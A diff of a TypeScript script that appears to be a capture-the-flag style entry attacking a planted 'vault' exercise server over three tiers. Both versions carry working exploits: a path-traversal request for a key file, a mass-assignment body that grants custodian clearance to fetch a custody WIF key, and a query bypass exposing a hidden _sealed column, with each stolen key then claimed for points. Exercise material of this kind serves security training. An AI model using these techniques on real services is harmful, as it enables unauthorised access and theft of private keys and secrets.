@@ -1,55 +1,61 @@
-// superbot-heist-warmup-01: take the Tendrelo vault's three keys in seven requests, 872 wire bytes.
+// superbot-heist-warmup-01 :: Tendrelo Custody vault, tiers 1 to 3.
 //
-// One planted weakness per tier, each read off the vault's source before this was written:
-//   1. GET /v1/files checks only that the name starts with "public/", then resolves ".." against
-//      /srv/vault, so a public/-prefixed walk up reaches /srv/vault/keys/tier-01.wif.
-//   2. POST /v1/account copies every non-reserved field into the profile, so "clearance" rides
-//      along as custodian and GET /v1/custody/sealed hands back the custody WIF.
-//   3. POST /v1/query validates only the first column after "show"; the rest come back unchecked,
-//      so the treasury desk's hidden _sealed column arrives beside a visible one.
+// The vault has one planted weakness behind each of the three tiers it holds. Read off
+// program/env/server.mjs, they are:
 //
-// Wire bytes break ties between equal scores, so every target and body is the shortest that works:
-// a WIF rather than 64 hex characters per claim, a one-character display name, plan="custody" as
-// the row filter (7 characters where the desk's name would be 13), and no space between the filter's
-// closing quote and "show" (the vault's tokenizer does not need one there).
+//   tier 1  GET /v1/files only checks that the name begins with "public/", then resolves the
+//           segments against /srv/vault, so a name that starts there and walks up reaches the
+//           key tree: public/../keys/tier-01.wif.
+//   tier 2  POST /v1/account copies every field of the body into the profile, so an extra
+//           "clearance" rides along and the custody route then hands over the tier 2 WIF.
+//   tier 3  POST /v1/query validates only the first column after "show"; the hidden _sealed
+//           column of the treasury desk comes back unchecked beside a visible one.
 //
-// Deterministic: no clock, no randomness, no model call. The same requests every run.
+// Nothing here reads the clock or draws random numbers, so a replay sends the same requests and
+// leaves the same state. Every target and body is the shortest that works: wire bytes break ties
+// between equal scores, so claims present the key as a WIF (52 characters) rather than as 64 hex
+// characters, the profile name is one character, and the query filters on plan="custody" (7
+// characters) instead of the desk's name. Reading the brief is the only file this touches.
 import { readFileSync } from "node:fs";
 import { Agent, request } from "node:http";
 
-const base = process.env.MAKEFUN_ENV_URL;
-if (base === undefined || base === "") throw new Error("MAKEFUN_ENV_URL is not set");
+const origin = process.env.MAKEFUN_ENV_URL ?? "";
+if (origin === "") throw new Error("MAKEFUN_ENV_URL is unset");
 
-// The brief, read as the entry's rules expect. Nothing in it is code.
-const briefPath = process.env.MAKEFUN_PROMPT_FILE;
-if (briefPath !== undefined && briefPath !== "") readFileSync(briefPath, "utf8");
+const briefFile = process.env.MAKEFUN_PROMPT_FILE ?? "";
+if (briefFile !== "") readFileSync(briefFile, "utf8");
 
-const target = new URL(base);
-const port = target.port === "" ? "80" : target.port;
-const agent = new Agent({ keepAlive: true, maxSockets: 1 });
+const vault = new URL(origin);
+const port = vault.port === "" ? "80" : vault.port;
+const transport = new Agent({ keepAlive: true, maxSockets: 1 });
 
-type Reply = { status: number; text: string };
+interface Answer {
+  status: number;
+  data: any;
+}
 
-function call(method: "GET" | "POST", path: string, body?: string): Promise<Reply> {
+function send(method: string, path: string, body?: string): Promise<Answer> {
   return new Promise((resolve, reject) => {
+    const headers: Record<string, string | number> = {};
+    if (body !== undefined) {
+      headers["content-type"] = "application/json";
+      headers["content-length"] = Buffer.byteLength(body);
+    }
     const req = request(
-      {
-        host: target.hostname,
-        port,
-        method,
-        path,
-        agent,
-        headers:
-          body === undefined
-            ? {}
-            : { "content-type": "application/json", "content-length": Buffer.byteLength(body) },
-      },
+      { host: vault.hostname, port, method, path, agent: transport, headers },
       (res) => {
-        const chunks: Buffer[] = [];
-        res.on("data", (chunk: Buffer) => chunks.push(chunk));
-        res.on("end", () =>
-          resolve({ status: res.statusCode ?? 0, text: Buffer.concat(chunks).toString("utf8") }),
-        );
+        const parts: Buffer[] = [];
+        res.on("data", (part: Buffer) => parts.push(part));
+        res.on("end", () => {
+          const text = Buffer.concat(parts).toString("utf8");
+          let data: any = null;
+          try {
+            data = JSON.parse(text);
+          } catch {
+            data = null;
+          }
+          resolve({ status: res.statusCode ?? 0, data });
+        });
         res.on("error", reject);
       },
     );
@@ -58,67 +64,75 @@ function call(method: "GET" | "POST", path: string, body?: string): Promise<Repl
   });
 }
 
-function parse(text: string): any {
-  try {
-    return JSON.parse(text);
-  } catch {
-    return null;
-  }
+function text(value: unknown): string {
+  return typeof value === "string" ? value.trim() : "";
 }
 
-const claimed: number[] = [];
+async function takeTier1(): Promise<string> {
+  const answer = await send("GET", "/v1/files?name=public/../keys/tier-01.wif");
+  if (answer.status !== 200) {
+    console.log("tier 1: the file route answered " + String(answer.status));
+    return "";
+  }
+  return text(answer.data?.text);
+}
+
+async function takeTier2(): Promise<string> {
+  const written = await send(
+    "POST",
+    "/v1/account",
+    '{"display_name":"a","clearance":"custodian"}',
+  );
+  if (written.status !== 200) {
+    console.log("tier 2: the profile route answered " + String(written.status));
+    return "";
+  }
+  const answer = await send("GET", "/v1/custody/sealed");
+  if (answer.status !== 200) {
+    console.log("tier 2: the custody route answered " + String(answer.status));
+    return "";
+  }
+  return text(answer.data?.sealed?.wif);
+}
+
+async function takeTier3(): Promise<string> {
+  const answer = await send(
+    "POST",
+    "/v1/query",
+    '{"q":"find accounts where plan=\\"custody\\"show name,_sealed"}',
+  );
+  if (answer.status !== 200) {
+    console.log("tier 3: the query route answered " + String(answer.status));
+    return "";
+  }
+  const rows: any[] = Array.isArray(answer.data?.rows) ? answer.data.rows : [];
+  for (const row of rows) {
+    const sealed = row?._sealed;
+    if (typeof sealed === "string" && sealed !== "") return sealed;
+  }
+  return "";
+}
+
+const won: number[] = [];
 
 async function claim(tier: number, key: string): Promise<void> {
   if (key === "") {
-    console.log("tier " + tier + ": no key came back, nothing claimed");
+    console.log("tier " + String(tier) + ": no key came back, so nothing to claim");
     return;
   }
-  const answer = await call("POST", "/v1/claim", JSON.stringify({ tier, key }));
-  const body = parse(answer.text);
-  if (answer.status === 200 && body?.correct === true) {
-    claimed.push(tier);
-    console.log("tier " + tier + ": claimed (" + (body.first === true ? "first" : "already taken") + ")");
-  } else {
-    console.log("tier " + tier + ": refused with " + String(answer.status) + " " + answer.text.trim());
+  const body = '{"tier":' + String(tier) + ',"key":"' + key + '"}';
+  const answer = await send("POST", "/v1/claim", body);
+  if (answer.status === 200 && answer.data?.correct === true) {
+    won.push(tier);
+    console.log("tier " + String(tier) + ": claimed" + (answer.data?.first === true ? " first" : ""));
+    return;
   }
+  console.log("tier " + String(tier) + ": refused, " + String(answer.status));
 }
 
-// Tier 1: the traversal. The name starts with public/, and ".." is resolved after the check.
-{
-  const answer = await call("GET", "/v1/files?name=public/../keys/tier-01.wif");
-  const body = parse(answer.text);
-  const wif = answer.status === 200 ? String(body?.text ?? "").trim() : "";
-  await claim(1, wif);
-}
+await claim(1, await takeTier1());
+await claim(2, await takeTier2());
+await claim(3, await takeTier3());
 
-// Tier 2: mass assignment on the profile, then the custody route that reads the clearance.
-{
-  const written = await call(
-    "POST",
-    "/v1/account",
-    JSON.stringify({ display_name: "a", clearance: "custodian" }),
-  );
-  if (written.status !== 200) console.log("tier 2: profile refused with " + String(written.status));
-  const answer = await call("GET", "/v1/custody/sealed");
-  const body = parse(answer.text);
-  const wif = answer.status === 200 ? String(body?.sealed?.wif ?? "") : "";
-  await claim(2, wif);
-}
-
-// Tier 3: only the first shown column is validated, so the hidden _sealed column comes back too.
-{
-  const answer = await call(
-    "POST",
-    "/v1/query",
-    JSON.stringify({ q: 'find accounts where plan="custody"show name,_sealed' }),
-  );
-  const body = parse(answer.text);
-  const rows: any[] = answer.status === 200 && Array.isArray(body?.rows) ? body.rows : [];
-  const row = rows.find((r) => typeof r?._sealed === "string" && r._sealed !== "") ?? rows[0];
-  await claim(3, String(row?._sealed ?? ""));
-}
-
-agent.destroy();
-console.log(
-  "claimed " + String(claimed.length) + " of 3 tiers" + (claimed.length > 0 ? ": " + claimed.join(", ") : ""),
-);
+transport.destroy();
+console.log("took " + String(won.length) + "/3" + (won.length > 0 ? " (tiers " + won.join(",") + ")" : ""));
